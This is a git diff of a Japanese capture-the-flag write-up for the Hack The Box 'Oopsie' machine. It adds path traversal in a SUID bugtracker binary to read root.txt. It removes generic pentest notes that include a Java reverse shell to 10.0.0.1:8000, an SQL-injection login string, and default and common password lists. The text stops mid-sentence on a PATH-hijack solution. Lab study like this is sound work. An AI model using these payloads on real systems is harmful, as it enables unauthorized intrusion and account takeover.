@@ -121,7 +121,7 @@ $ cat user.txt
 f2c74ee8db7983851ab2a96a44eb7981
 ```
 
-## Lateral Movement
+## 管理者権限を取得
 
 エスカレーションする方法を探す。
 現状、サーバの中を自由に歩けるようになったが、管理者権限は得られていない。
@@ -185,6 +185,10 @@ which bugtracker
 
 ```/usr/bin```にはパスが通っているので、
 bugtrackerを実行してみる。
+
+```/root/reports/```配下のファイルを```cat```する挙動なので、
+1階層上にあるだろうroot.txtを出力してみるとFlagが得られた。
+
 ```
 robert@oopsie:/var/www/html/cdn-cgi/login$ bugtracker
 bugtracker
@@ -199,120 +203,22 @@ Provide Bug ID: 11
 
 cat: /root/reports/11: No such file or directory
 
-```
+robert@oopsie:~$ bugtracker
+bugtracker
 
+------------------
+: EV Bug Tracker :
+------------------
 
-FTPに繋いでみる。
+Provide Bug ID: ../root.txt
+../root.txt
+---------------
 
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ ftp crocodile.htb                                                         
-```
-
-MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
-```
-
-RemoteDesctopに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
-```
-
-SMBに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
-
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
-
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
-
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
+af13b0bee69f8a877c3faf667f7beacf
 
 ```
 
-#impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+### 公式解答
 
-```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
-```
-
-ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-ブラウザにログインして、それっぽいID/PWで試し見る
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-ソフトバージョンをもとに、github等で脆弱性まとめがないか探してみる。
-ついでに、mfsconsole関連で攻撃方法がないか調べてみる。
-
-## 管理者権限を取得
-
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
-
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+bugtracker内部でcatコマンドを使っているため、
+```/bin/sh```をcatファイルというファイル名にして、```tmp
